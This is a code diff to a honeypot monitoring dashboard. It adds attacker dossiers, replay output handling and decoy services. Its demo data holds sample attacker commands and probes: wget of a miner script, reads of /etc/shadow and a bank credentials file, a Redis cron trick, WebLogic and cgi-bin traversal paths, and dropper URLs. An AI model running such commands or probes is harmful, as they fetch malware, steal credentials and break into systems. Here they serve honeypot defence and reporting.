@@ -345,6 +345,11 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .term{background:#030207;border:1px solid var(--line);padding:14px;font-size:13px;height:280px;overflow:hidden;white-space:pre-wrap}
 .term .p{color:var(--rd)}.term .o{color:#9fb3c8}.term .c{color:var(--yl)}
 .term .cur{color:var(--yl);animation:blink 1s steps(1) infinite}
+.term .ocut,.dterm .ocut{color:var(--yl)}
+.dterm .p{color:var(--rd)}.dterm .c{color:var(--yl)}
+.more{all:unset;cursor:pointer;color:var(--cy);font-size:11px;margin-left:8px}
+.more:hover{text-decoration:underline}
+.more:focus-visible{outline:2px solid var(--yl);outline-offset:2px}
 @keyframes blink{50%{opacity:0}}
 .livebadge{font-size:13px;color:var(--rd);border:1px solid var(--rd);padding:2px 8px;margin-left:8px;vertical-align:middle;letter-spacing:.05em}
 .ltabs{display:flex;flex-wrap:wrap;gap:6px;margin:0 0 6px}.ltabs:empty{display:none}
@@ -564,7 +569,8 @@ button:focus-visible,textarea:focus-visible{outline:2px solid var(--yl);outline-
   .dos{position:static;background:none;backdrop-filter:none;padding:0;overflow:visible}
   .dosIn{box-shadow:none;border:1px solid #000;background:#fff;color:#000}
   .dosIn *{color:#000!important;background:#fff!important;border-color:#999!important;max-height:none!important}
-  .dosIn .x,.dacts{display:none!important}
+  .dosIn .x,.dacts,.more{display:none!important}
+  .oRest[hidden]{display:inline!important}
 }
 </style>
 <div class="dos" id="dos" hidden role="dialog" aria-modal="true" aria-labelledby="dosName"><div class="dosIn" id="dosIn"></div></div>
@@ -592,11 +598,21 @@ button:focus-visible,textarea:focus-visible{outline:2px solid var(--yl);outline-
     <label for="s_ABUSEIPDB_AUTO">Report every banned attacker</label><input type="checkbox" id="s_ABUSEIPDB_AUTO" data-k="ABUSEIPDB_AUTO">
     <label for="s_ABUSEIPDB_DAILY">At most this many a day</label><input type="number" min="1" max="1000" id="s_ABUSEIPDB_DAILY" data-k="ABUSEIPDB_DAILY"></div>
   </fieldset>
+  <fieldset><legend>URLhaus</legend>
+    <p class="help" style="margin-top:0">Share the malware URLs attackers try to download with <a href="https://urlhaus.abuse.ch" target="_blank" rel="noopener noreferrer">URLhaus</a> (abuse.ch), anonymously. The dossier also shows the network's abuse mailbox from RDAP, for a direct report.</p>
+    <div class="row2"><label for="s_URLHAUS_SUBMIT">Submit dropper URLs</label><input type="checkbox" id="s_URLHAUS_SUBMIT" data-k="URLHAUS_SUBMIT">
+    <label for="s_URLHAUS_DAILY">At most this many a day</label><input type="number" min="1" max="1000" id="s_URLHAUS_DAILY" data-k="URLHAUS_DAILY"></div>
+  </fieldset>
   <fieldset><legend>Canary tokens in the bait files</legend>
     <p class="help" style="margin-top:0">The fake <code>/.env</code> and <code>/.aws/credentials</code> hand out these keys. On <a href="https://canarytokens.org/nest/" target="_blank" rel="noopener noreferrer">canarytokens.org</a> choose <b>AWS API key</b>, enter your email, and paste the key ID and secret here: you get an email whenever someone tries them, from anywhere. Empty means invented keys.</p>
     <div class="row2"><label for="s_BAIT_AWS_KEY_ID">AWS access key ID</label><div class="sec" data-sec="BAIT_AWS_KEY_ID"></div>
     <label for="s_BAIT_AWS_SECRET">AWS secret access key</label><div class="sec" data-sec="BAIT_AWS_SECRET"></div>
     <label for="s_BAIT_AI_KEY">AI key in the bait files</label><div class="sec" data-sec="BAIT_AI_KEY"></div></div>
+  </fieldset>
+  <fieldset><legend>Fake shell output</legend>
+    <p class="help" style="margin-top:0">How much of a command's output is kept for the live view, the dossier and the replay. Anything beyond this is dropped and marked as cut.</p>
+    <div class="row2"><label for="s_OUT_MAX">Bytes kept per command</label><input type="number" min="1024" max="1048576" id="s_OUT_MAX" data-k="OUT_MAX">
+    <label for="s_SESSION_OUT_MAX">Bytes kept per session</label><input type="number" min="4096" max="8388608" id="s_SESSION_OUT_MAX" data-k="SESSION_OUT_MAX"></div>
   </fieldset>
   <fieldset><legend>Public page</legend>
     <div class="row2"><label for="s_PUBLIC_PAGE">Anonymized page at /atlas-ice/public/</label><input type="checkbox" id="s_PUBLIC_PAGE" data-k="PUBLIC_PAGE"></div>
@@ -793,7 +809,7 @@ const onEvent=(e,count)=>{
 };
 
 /* ---------- replay shell ---------- */
-const DEMO_REPLAY=[{cmd:'uname -a',out:'Linux backup-office 5.15.0-91-generic x86_64 GNU/Linux'},{cmd:'ls /srv/invoices',out:'2024_Q1.zip  2024_Q2.zip  vip_clients.xlsx  bank_credentials.txt'},{cmd:'cat /srv/invoices/bank_credentials.txt',out:'office home banking - user: accounting  pass: Spr1ngtime!2024'},{cmd:'wget http://xx.xx.xx.xx/xmrig.sh',out:'Connecting... 0.3 KB/s  [=>        ] 2%  ETA 6h 12m'},{cmd:'sudo su',out:'[sudo] password for admin: \nSorry, try again.'}];
+const DEMO_REPLAY=[{cmd:'uname -a',out:'Linux backup-office 5.15.0-91-generic x86_64 GNU/Linux'},{cmd:'ls /srv/invoices',out:'2024_Q1.zip  2024_Q2.zip  vip_clients.xlsx  bank_credentials.txt'},{cmd:'ps aux',out:'USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\nroot           1  0.0  0.0 169456 13240 ?        Ss   Nov02   0:12 /sbin/init\nroot         412  0.0  0.0  72344  6100 ?        Ss   Nov02   0:03 /usr/sbin/sshd -D\nroot         558  0.2  0.9 4023124 61720 ?      Ssl  Nov02  11:40 /usr/bin/dockerd\nroot         601  0.1  0.6 2210312 42988 ?      Ssl  Nov02   7:12 /usr/bin/containerd\nroot         890  0.0  0.0  18104  3420 ?        Ss   Nov02   0:01 /usr/sbin/cron -f\nroot        1034  0.0  0.3  98652 24744 ?        Ssl  Nov02   0:44 /usr/lib/postgresql/15/bin/postgres\nroot        1201  0.4  1.2 1888300 81230 ?      Ssl  Nov02  19:02 /usr/bin/qdrant\nroot        1440  0.0  0.0  44716  5210 ?        Ss   Nov02   0:00 /usr/sbin/nginx -g daemon off;\nroot        1502  0.0  0.1  88220 11840 ?        Sl   Nov02   0:11 nvidia-persistenced --persistence-mode\nollama      2088  0.6  3.4 7102112 229984 ?     Ssl  Nov02  42:17 /usr/local/bin/ollama serve\nroot        3355  0.0  0.0  21412  4372 ?        Ss   08:14   0:00 sshd: admin [priv]\nadmin       3411  0.0  0.0  22640  5512 ?        S    08:14   0:00 sshd: admin@pts/2\nadmin       3412  0.0  0.0  10212  4988 pts/2    Ss   08:14   0:00 -bash\nroot        3990  0.0  0.0  21412  4336 ?        Ss   09:41   0:00 sshd: unknown [priv]\nroot        3991  0.0  0.0   8256  1244 ?        S    09:41   0:00 sshd: [net]'},{cmd:'cat /srv/invoices/bank_credentials.txt',out:'office home banking - user: accounting  pass: Spr1ngtime!2024'},{cmd:'wget http://xx.xx.xx.xx/xmrig.sh',out:'Connecting... 0.3 KB/s  [=>        ] 2%  ETA 6h 12m'},{cmd:'sudo su',out:'[sudo] password for admin: \nSorry, try again.'}];
 let replay=DEMO_REPLAY,replayIp='',gen=0;
 const term=$('term');
 // new lines keep the shell at the bottom, unless the reader scrolled up to read
@@ -805,16 +821,20 @@ const play=async()=>{
   const my=++gen;
   if(!replay.length){term.textContent='';term.append(span('p','root@backup-office:~# '),span('cur','█'));return}
   if(STILL){ // reduced motion: the last session appears already written
-    term.textContent='';for(const {cmd,out} of replay)term.append(span('p','root@backup-office:~# '),span('c',cmd+'\n'),span('o',(out||'')+'\n'));
+    term.textContent='';replay.forEach((c,i)=>{term.append(span('p','root@backup-office:~# '),span('c',c.cmd+'\n'),outNode('r:'+i,c.out,c.trunc))});
     term.scrollTop=term.scrollHeight;return}
   for(;;){
     term.innerHTML='';term._follow=true;
-    for(const {cmd,out} of replay){
-      for(const [k,t,sp] of [['p','root@backup-office:~# ',0],['c',cmd+'\n',60],['o',out+'\n',6]]){
+    for(const [i,c] of replay.entries()){
+      const p=outParts(c.out);
+      for(const [k,t,sp] of [['p','root@backup-office:~# ',0],['c',c.cmd+'\n',60],['o',p.head,6]]){
         const s=document.createElement('span');s.className=k;term.append(s);
         if(!sp)s.textContent=t;else for(const ch of t){if(my!==gen)return;s.textContent+=ch;if(ch==='\n')toEnd();await wait(sp)}
         toEnd();
       }
+      if(p.rest){const w=document.createElement('span');w.className='o';
+        if(EXPAND.has('r:'+i))outFill(w,p.rest,c.trunc);else outRest(w,'r:'+i,p.rest,c.trunc,p.nl);
+        term.append(w);toEnd()}
       await wait(500);
     }
     await wait(4000);if(my!==gen)return;
@@ -827,6 +847,35 @@ let LIVES=[],SEL='',REPINFO=null;
 const clock=s=>{s=Math.floor(s);return s>=3600?`${Math.floor(s/3600)}:${String(Math.floor(s%3600/60)).padStart(2,'0')}:${String(s%60).padStart(2,'0')}`:`${Math.floor(s/60)}:${String(s%60).padStart(2,'0')}`};
 const when=t=>new Date(t).toLocaleString('en-GB',{day:'numeric',month:'short',hour:'2-digit',minute:'2-digit'});
 const span=(cls,t)=>{const e=document.createElement('span');if(cls)e.className=cls;e.textContent=t;return e};
+/* Long outputs collapse to their first lines behind a keyboard-reachable
+ * "show all" button; an output the brain cut (Cmd.trunc) is always flagged,
+ * never just a line that stops halfway. EXPAND remembers what was opened so a
+ * redraw does not fold it back. */
+const OUT_LINES=12,OUT_CHARS=1400,EXPAND=new Set();
+const outParts=out=>{
+  if(!out)return{head:'',rest:'',nl:0};
+  const lines=out.split('\n');
+  if(lines.length>OUT_LINES)return{head:lines.slice(0,OUT_LINES).join('\n')+'\n',rest:lines.slice(OUT_LINES).join('\n')+'\n',nl:lines.length-OUT_LINES};
+  if(out.length>OUT_CHARS)return{head:out.slice(0,OUT_CHARS)+'\n',rest:out.slice(OUT_CHARS)+'\n',nl:0};
+  return{head:out+'\n',rest:'',nl:0};
+};
+const ocutMark=()=>{const c=document.createElement('span');c.className='ocut';c.textContent='[output cut — rest not kept]\n';return c};
+const outFill=(w,rest,trunc)=>{w.textContent=rest;if(trunc)w.append(ocutMark())};
+const outRest=(w,key,rest,trunc,nl)=>{
+  const r=document.createElement('span');r.className='oRest';r.hidden=true;r.textContent=rest;
+  if(trunc)r.append(ocutMark());
+  const m=document.createElement('button');m.type='button';m.className='more';m.dataset.k=key;
+  m.textContent=nl>0?`+ ${nl} lines — show all`:'+ more — show all';
+  w.append(r,m);
+};
+const outNode=(key,out,trunc)=>{
+  const w=document.createElement('span');w.className='o';
+  const p=outParts(out);
+  if(!out){if(trunc)w.append(ocutMark());return w}
+  if(!p.rest||EXPAND.has(key)){outFill(w,p.head+p.rest,trunc);return w}
+  w.append(document.createTextNode(p.head));outRest(w,key,p.rest,trunc,p.nl);
+  return w;
+};
 const ipBtn=ip=>{if(PUBLIC)return span('ip',ip);const e=document.createElement('button');e.type='button';e.dataset.ip=ip;e.textContent=ip;e.title='Open the dossier';return e};
 const LABEL={data:'Customer data',aikeys:'AI API keys',dbcreds:'Database credentials',syspass:'System passwords and SSH keys',persist:'Persistence',payload:'Download and run',miner:'Crypto mining',botnet:'Botnet',tracks:'Covering tracks',recon:'Reconnaissance'};
 const goals=ids=>(ids||[]).length?[span('goal','after: '+ids.slice(0,3).map(i=>LABEL[i]||i).join(', '))]:[];
@@ -837,7 +886,7 @@ const drawHead=()=>{
     const n=cur.cmds.length;
     const hm=cur.human?[span('ban','HUMAN'+(cur.humanWhy&&cur.humanWhy.length?': '+cur.humanWhy.join('; '):''))]:[];
     const bn=cur.ban&&cur.ban.active?[span('ban','banned'+(cur.ban.left?` · ${cur.ban.left} left`:''))]:[];
-    headLine(h,[span('',cur.oneOff?'One-off commands':(cur.idle?'Inside · inactive':'Inside now')),ipBtn(cur.ip),cur.country||'Unknown',...(cur.client?[cur.client]:[]),span('clk',clock(Math.max(0,(Date.now()-Date.parse(cur.start))/1000))),`${n} command${n===1?'':'s'}`,...hm,...bn,...goals(cur.intents)]);
+    headLine(h,[span('',cur.oneOff?'One-off commands':(cur.idle?'Inside · inactive':'Inside now')),ipBtn(cur.ip),cur.country||'Unknown',...(cur.client?[cur.client]:[]),span('clk',clock(Math.max(0,(Date.now()-Date.parse(cur.start))/1000))),`${cur.total&&cur.total!==n?`${n} of ${cur.total}`:n} command${(cur.total||n)===1?'':'s'}`,...hm,...bn,...goals(cur.intents)]);
   }else if(REPINFO){
     const r=REPINFO;
     if(r.boss)headLine(h,[span('','Boss fight replay'),ipBtn(r.ip),r.country||'Unknown']);
@@ -857,12 +906,13 @@ const drawLive=()=>{
   for(const x of LIVES){
     const b=document.createElement('button');b.type='button';b.setAttribute('role','tab');b.dataset.live=x.id;
     b.setAttribute('aria-selected',x.id===SEL?'true':'false');
-    b.textContent=`${x.ip} · ${x.cc||'??'} · ${x.cmds.length}${x.oneOff?' one-off':''}${x.idle?' inactive':''}${x.human?' · HUMAN':''}${x.ban&&x.ban.active?' banned':''}`;tabs.append(b);
+    b.textContent=`${x.ip} · ${x.cc||'??'} · ${x.total||x.cmds.length}${x.oneOff?' one-off':''}${x.idle?' inactive':''}${x.human?' · HUMAN':''}${x.ban&&x.ban.active?' banned':''}`;tabs.append(b);
   }
   drawHead();
   const cur=LIVES.find(x=>x.id===SEL);term.textContent='';
   const PR=cur.proto==='telnet'?'router# ':'root@backup-office:~# ';
-  for(const {cmd,out} of cur.cmds){term.append(span('p',PR),span('c',cmd+'\n'),span('o',(out||'')+(out?'\n':'')))}
+  if(cur.total&&cur.total>cur.cmds.length)term.append(span('ocut',`(${cur.total-cur.cmds.length} earlier commands not kept)\n`));
+  cur.cmds.forEach((c,i)=>{term.append(span('p',PR),span('c',c.cmd+'\n'),outNode(SEL+':'+i,c.out,c.trunc))});
   if(!cur.oneOff)term.append(span('p',PR),span('cur','█'));
   toEnd();
 };
@@ -881,6 +931,9 @@ const onLive=list=>{
   LIVE_READY=true;drawLive();
 };
 document.addEventListener('click',e=>{const t=e.target.closest('[data-live]');if(t){SEL=t.dataset.live;drawLive()}});
+// "show all" under a long command output expands it in place and stays open on redraws
+document.addEventListener('click',e=>{const m=e.target.closest('.more');if(!m)return;EXPAND.add(m.dataset.k);
+  const r=m.parentElement&&m.parentElement.querySelector('.oRest');if(r)r.hidden=false;m.remove()});
 // tick only the clock: redrawing the header would replace the IP button under the pointer
 setInterval(()=>{const c=$('termHead').querySelector('.clk'),cur=LIVES.find(x=>x.id===SEL);if(c&&cur)c.textContent=clock(Math.max(0,(Date.now()-Date.parse(cur.start))/1000))},1000);
 
@@ -1142,7 +1195,17 @@ const DECOY=[
   ['es','Elasticsearch','9200',[' ____ ','(____)','(____)'],'notes & deletes','requests'],
   ['eth','Ethereum','8545',['  /\\  ',' <()> ','  \\/  '],'heists','calls'],
   ['redis','Redis','6379',[' /--\\ ','|cube|',' \\--/ '],'tricks','commands'],
-  ['docker','Docker API','2375',['  ## .  ',' ##### =',' \\___/  '],'hijack attempts','requests']];
+  ['docker','Docker API','2375',['  ## .  ',' ##### =',' \\___/  '],'hijack attempts','requests'],
+  ['weblogic','WebLogic console','7001',[' .-----. ','| o   o |',' \\_____/ '],'exploit hits','requests'],
+  ['pulsar','Pulsar admin','8080',['  ))  )) ',' |( || )|',' |     | '],'uploads','requests'],
+  ['btc','Bitcoin Core','8332',[' .-----. ',' ( BTC ) ','  `---`  '],'heists','calls'],
+  ['galah','Galah LLM honeypot','8888',[' /\\_/\\ ','|* LLM|',' \\___/ '],'exploit probes','requests'],
+  ['gopot','go-pot tarpit','8089',['.=====.','|$key$|','|$key$|'],'long holds','requests'],
+  ['smtp','Postfix :25','25',['  ___  ',' |@ | ',' |__|>'],'logins & spam','connects'],
+  ['pop3','POP3 :110','110',[' .--. ',' |> | ',' `--\' '],'logins','connects'],
+  ['imap','Dovecot :143','143',[' [=]  ',' |#|=>',' [_]  '],'logins','connects'],
+  ['ftp','ProFTPD :21','21',[' _-FTP ','|_ _ >','|____|'],'files moved','connects'],
+  ['adb','Android ADB :5555','5555',[' .---. ',' |[o]| ',' |___|>'],'commands','connects']];
 const AITRAP=[
   ['ollama','Free GPU (Ollama)','11434',[' [GPU] ','|~~~~~|',' 0.5w/s'],'stolen prompts','requests'],
   ['gateway','Bait AI key','8088',[' sk-proj ','[*****]=>',' /v1/ x '],'key uses','requests'],
@@ -1315,13 +1378,24 @@ const demoDossier=ip=>{
   const cat={miner:['Hacking','Exploited Host'],botnet:['Hacking','Exploited Host'],dropper:['Hacking'],hijacker:['Hacking','Exploited Host'],hammer:['Brute-Force','Web App Attack'],secrets:['Web App Attack'],crawler:['Bad Web Bot']}[sid]||['Hacking'];
   const cats=[...new Set([...(base.logins?['Brute-Force','SSH']:base.tarpitSec?['Port Scan','SSH']:[]),...cat])];
   return {...base,speciesId:sid,traps:base.tarpitSec?3:0,timeline:tl.reverse(),commands:base.sample||[],hosts:(base.sample||[]).some(x=>/\[link\]/.test(x))?['[link]']:[],images:[],tags:[base.species],
-    banned:true,ban:{active:true,left:'22h41m',scenario:'atlas-ice/honeypot-ban',known:true},reported:'',abuseScore:0,node:'Demo',family:fm?{name:fm.name,size:fm.size,peers:fm.members.map(m=>m.ip).filter(x=>x!==ip).slice(0,12)}:null,
-    abuse:{enabled:true,demo:true,categories:cats,comment:`Honeypot (ATLAS//ICE): ${base.logins?`SSH brute force (${base.logins} login attempts); `:''}${base.cmds?`${base.cmds} commands in a honeypot; `:''}${esc(base.species).toLowerCase()} behaviour.`}};
+    keys:/authorized_keys/.test(base.sample||[])?['ssh-ed25519 SHA256:Demo7FakeKeyFingerprintDoNotUse']:[],payloads:(base.sample||[]).some(x=>/wget|curl/.test(x))?['/tmp/amd64','.i1']:[],
+    urls:(base.sample||[]).some(x=>/wget|curl/.test(x))?['http://185.220.101.4/b/amd64','http://45.95.147.200/static/install.sh']:[],emails:sid==='ransom'?['unlock@protonmail.example']:[],
+    galah:sid==='dropper'?['GET /cgi-bin/.%2e/.%2e/bin/sh','POST /HNAP1/']:[],gopot:sid==='dropper'?['GET /deploy.json','FTP /backups/prod-secrets.json']:[],gopotHeld:sid==='dropper'?372:0,
+    banned:true,ban:{active:true,left:'22h41m',scenario:'atlas-ice/honeypot-ban',known:true},reported:'',abuseScore:0,node:'Demo',family:fm?{name:fm.name,size:fm.size,peers:fm.members.map(m=>m.ip).filter(x=>x!==ip).slice(0,12)}:null,transcript:DEMO_REPLAY,
+    abuse:{enabled:true,demo:true,categories:cats,contact:'abuse@example-isp.net',net:'EXAMPLE-ISP',comment:`Honeypot (ATLAS//ICE): ${base.logins?`SSH brute force (${base.logins} login attempts); `:''}${base.cmds?`${base.cmds} commands in a honeypot; `:''}${esc(base.species).toLowerCase()} behaviour.`}};
 };
 const reportText=d=>[`ATLAS//ICE dossier · ${d.name}`,`IP: ${d.ip} · ${d.country||'Unknown'}`,`Species: ${d.species} (${d.rarity})`,`First seen: ${d.first} · last seen: ${d.last}`,
   d.seenOnly?'Never touched a trap: seen only in the feed.':`Tarpit: ${d.tarpitSec?dur(d.tarpitSec):'–'} · logins: ${d.logins} · commands: ${d.cmds}`,d.family?`Family: ${d.family.name} (${d.family.size} attackers)`:'',
-  (d.passwords||[]).length?`Credentials tried:\n  ${d.passwords.join('\n  ')}`:'',(d.commands||[]).length?`Commands:\n  ${d.commands.join('\n  ')}`:'',
-  (d.hosts||[]).length?`Download hosts: ${d.hosts.join(', ')}`:'',`Timeline (newest first):\n  ${(d.timeline||[]).map(x=>x.t.replace('T',' ').slice(0,19)+'  '+x.msg).join('\n  ')}`].filter(Boolean).join('\n');
+  (d.passwords||[]).length?`Credentials tried:\n  ${d.passwords.join('\n  ')}`:'',
+  (d.transcript||[]).length?`Transcript:\n${d.transcript.map(c=>`$ ${c.cmd}\n${c.out||''}${c.trunc?'[output cut — rest not kept]':''}`).join('\n')}`:((d.commands||[]).length?`Commands:\n  ${d.commands.join('\n  ')}`:''),
+  (d.hosts||[]).length?`Download hosts: ${d.hosts.join(', ')}`:'',
+  (d.keys||[]).length?`SSH keys planted:\n  ${d.keys.join('\n  ')}`:'',
+  (d.payloads||[]).length?`Files dropped or run: ${d.payloads.join(', ')}`:'',
+  (d.urls||[]).length?`URLs tried:\n  ${d.urls.join('\n  ')}`:'',
+  (d.emails||[]).length?`Emails left: ${d.emails.join(', ')}`:'',
+  (d.galah||[]).length?`Asked the LLM honeypot:\n  ${d.galah.join('\n  ')}`:'',
+  (d.gopot||[]).length?`go-pot tarpit: ${d.gopot.join(', ')}${d.gopotHeld?` (held ${dur(d.gopotHeld)} on the longest)`:''}`:'',
+  (d.abuse&&d.abuse.contact)?`Abuse contact: ${d.abuse.contact}${d.abuse.net?` (${d.abuse.net})`:''}`:'',`Timeline (newest first):\n  ${(d.timeline||[]).map(x=>x.t.replace('T',' ').slice(0,19)+'  '+x.msg).join('\n  ')}`].filter(Boolean).join('\n');
 const drawDossier=d=>{
   const r=RC[d.rarity]||'var(--cy)',sp=SPRITE[d.speciesId];
   const el=$('dosIn');el.style.setProperty('--r',r);
@@ -1338,12 +1412,19 @@ const drawDossier=d=>{
     ${(d.intents||[]).length?`<p class="dgoal">What it was after: ${d.intents.map(x=>`<b>${esc(x)}</b>`).join(' · ')}</p>`:''}
     <div class="dgrid">
       <section><h4>Timeline</h4><ul class="dtl">${(d.timeline||[]).map(x=>`<li><time datetime="${esc(x.t)}">${esc(new Date(x.t).toLocaleString('en-GB',{month:'short',day:'numeric',hour:'2-digit',minute:'2-digit'}))}</time><span>${esc(x.msg)}</span></li>`).join('')||'<li><span></span><span>Nothing recorded yet.</span></li>'}</ul></section>
-      <section${d.seenOnly?' hidden':''}><h4>What it typed</h4><pre class="dterm">${(d.passwords||[]).map(p=>`<span class="pw">login ${esc(p)}</span>`).join('\n')}${(d.passwords||[]).length&&(d.commands||[]).length?'\n':''}${(d.commands||[]).map(c=>'$ '+esc(c)).join('\n')||((d.passwords||[]).length?'':d.tarpitSec?'(nothing: it stayed stuck in the tarpit)':'(nothing: it never reached the fake shell)')}</pre>
+      <section${d.seenOnly?' hidden':''}><h4>What it typed</h4><pre class="dterm" id="dosTerm">${(d.passwords||[]).map(p=>`<span class="pw">login ${esc(p)}</span>`).join('\n')}${(d.passwords||[]).length&&(d.commands||[]).length?'\n':''}${(d.commands||[]).map(c=>'$ '+esc(c)).join('\n')||((d.passwords||[]).length?'':d.tarpitSec?'(nothing: it stayed stuck in the tarpit)':'(nothing: it never reached the fake shell)')}</pre>
       ${(d.hosts||[]).length||(d.images||[]).length?`<h4 style="margin-top:10px">Downloads from</h4><div class="tchips">${[...(d.hosts||[]),...(d.images||[]).map(i=>'image '+i)].map(h=>`<span class="tchip">${esc(h)}</span>`).join('')}</div>`:''}
+      ${(d.keys||[]).length?`<h4 style="margin-top:10px">SSH keys it planted</h4><div class="tchips">${d.keys.map(k=>`<span class="tchip">${esc(k)}</span>`).join('')}</div>`:''}
+      ${(d.payloads||[]).length?`<h4 style="margin-top:10px">Files dropped or run</h4><div class="tchips">${d.payloads.map(f=>`<span class="tchip">${esc(f)}</span>`).join('')}</div>`:''}
+      ${(d.urls||[]).length?`<h4 style="margin-top:10px">URLs it tried to download</h4><div class="tchips">${d.urls.map(u=>`<span class="tchip">${esc(u)}</span>`).join('')}</div>`:''}
+      ${(d.emails||[]).length?`<h4 style="margin-top:10px">Emails it left</h4><div class="tchips">${d.emails.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
+      ${(d.galah||[]).length?`<h4 style="margin-top:10px">Asked the LLM honeypot</h4><div class="tchips">${d.galah.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
+      ${(d.gopot||[]).length?`<h4 style="margin-top:10px">go-pot tarpit${d.gopotHeld?` · held ${dur(d.gopotHeld)} on the longest`:''}</h4><div class="tchips">${d.gopot.map(e=>`<span class="tchip">${esc(e)}</span>`).join('')}</div>`:''}
       ${d.family&&d.family.peers.length?`<h4 style="margin-top:10px">Same family</h4><div class="tchips">${d.family.peers.map(p=>`<button type="button" class="tchip" data-ip="${esc(p)}">${esc(p)}</button>`).join('')}</div>`:''}</section>
     </div>
     <div class="dabuse"${d.seenOnly?' hidden':''}><h4 style="margin:0 0 4px;font-size:14px;color:var(--dim)">Report</h4>
       <div class="tchips" style="align-items:center"><span style="font-size:14px">AbuseIPDB categories:</span>${(ab.categories||[]).map(c=>`<span class="tchip">${esc(c)}</span>`).join('')}</div>
+      ${ab.contact?`<p class="cm">Abuse mailbox for this network${ab.net?` (${esc(ab.net)})`:''}: <b>${esc(ab.contact)}</b></p>`:''}
       <p class="cm">${esc(ab.comment||'')}</p>
       <div class="dacts"><button type="button" id="dosRep" ${!ab.enabled||d.reported&&Date.now()-Date.parse(d.reported)<16*60000?'disabled':''}>${d.reported?'Report again':'Report to AbuseIPDB'}</button>
       <button type="button" id="dosRepBan" ${!ab.enabled||d.ban&&d.ban.active?'disabled':''}>Report + ban</button>
@@ -1357,6 +1438,12 @@ const drawDossier=d=>{
       <input id="dosReason" placeholder="reason (optional)" maxlength="120" spellcheck="false" autocomplete="off" aria-label="Ban reason">
       <button type="button" id="dosBan">Ban now</button></div>`}
       <div id="dosBanMsg" role="status"></div></div>`;
+  const tr=(d.transcript||[]);
+  if(tr.length){ // the recorded session beats the bare command list: same look, full output
+    const dt=$('dosTerm');dt.textContent='';
+    for(const p of (d.passwords||[])){dt.append(span('pw',`login ${p}`),document.createTextNode('\n'))}
+    tr.forEach((c,i)=>{dt.append(span('p','root@backup-office:~# '),span('c',c.cmd+'\n'),outNode('dos:'+d.ip+':'+i,c.out,c.trunc))});
+  }
 };
 /* ---------- settings ---------- */
 let SET=null,setPoll=0,setBack=null;
@@ -1533,7 +1620,7 @@ const demo=()=>{
   const W=[18,10,9,6,7,6,5,4,4,5],K=Object.keys(C);
   const pick=()=>{let r=Math.random()*W.reduce((a,b)=>a+b),i=0;while((r-=W[i])>0)i++;return K[i]};
   const ip=()=>`${[45,61,80,103,118,141,185,193,212][Math.random()*9|0]}.${Math.random()*255|0}.x.x`;
-  const MSG={1:['trapped in the fake SSH banner','broke free after 42 min','back for visit 3: quicksand, a line every 60s'],2:['tries login root / 123456','$ wget http://xx.xx.xx.xx/xmrig.sh','$ cat /etc/passwd','got into the fake shell','grabbed the bait /.env from a website','left a ransom note in Elasticsearch','is 300 junk pages deep in the maze','WordPress login admin / admin123 · answered one byte a second','router# /bin/busybox ECCHI','tried the Redis cron trick: CONFIG SET dir /var/spool/cron/','AI agent called server-shell cat /etc/shadow','tried to drain the wallet to 0x8f2a…','AI agent followed the breadcrumb and checked in','AI agent is 30 steps deep in the token burner','is stealing the fake GPU (llama3.1:70b): write a convincing bank login email','used the AI key stolen from the bait .env','read /llms.txt, a file only AI agents look for'],3:['banned on every port']};
+  const MSG={1:['trapped in the fake SSH banner','broke free after 42 min','back for visit 3: quicksand, a line every 60s'],2:['tries login root / 123456','$ wget http://xx.xx.xx.xx/xmrig.sh','$ cat /etc/passwd','got into the fake shell','grabbed the bait /.env from a website','left a ransom note in Elasticsearch','is 300 junk pages deep in the maze','WordPress login admin / admin123 · answered one byte a second','router# /bin/busybox ECCHI','tried the Redis cron trick: CONFIG SET dir /var/spool/cron/','AI agent called server-shell cat /etc/shadow','tried to drain the wallet to 0x8f2a…','tried to drain the Bitcoin wallet (sendtoaddress bc1qthief9…)','tried a WebLogic exploit path (/console/css/%252e%252e%252fconsole.portal)','uploaded a Pulsar function (miner.py): code execution','AI agent followed the breadcrumb and checked in','AI agent is 30 steps deep in the token burner','is stealing the fake GPU (llama3.1:70b): write a convincing bank login email','used the AI key stolen from the bait .env','read /llms.txt, a file only AI agents look for'],3:['banned on every port']};
   const mk=(e={})=>{const st=Math.min(3,Math.max(1,+e.stage||1)),cc=C[e.country]?e.country:pick();return{stage:st,ip:e.ip||ip(),cc,country:C[cc][0],lat:C[cc][1],lon:C[cc][2],msg:e.msg||MSG[st][Math.random()*MSG[st].length|0],kind:e.kind}};
   for(let i=0;i<600;i++){const e=mk({stage:Math.random()<.62?1:Math.random()<.55?2:3});S.stages[e.stage-1]++;const c=S.countries[e.cc]||(S.countries[e.cc]={name:e.country,n:0});c.n++;if(e.stage===1)S.seconds+=900+Math.random()*4000;if(e.stage===2&&Math.random()<.4)S.ai++;if(e.stage===3)S.bans++}
   S.now=17;draw();
@@ -1587,7 +1674,7 @@ const demo=()=>{
   if(location.hash==='#public'){PUBLIC=true;for(const id of ['unlockRow','demoBox','bossBox'])$(id).hidden=true;$('credit').hidden=false;$('stat').textContent='Demo of the public page'}
   const ag=m=>new Date(now-m*60000).toISOString();
   DEC={mazePages:48210,ssh:{hits:1320,big:141,last:ag(2)},telnet:{hits:2210,big:388,last:ag(1)},mcp:{hits:9,big:9,last:ag(300)},maze:{hits:4821,big:0,last:ag(4)},
-    wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)}};
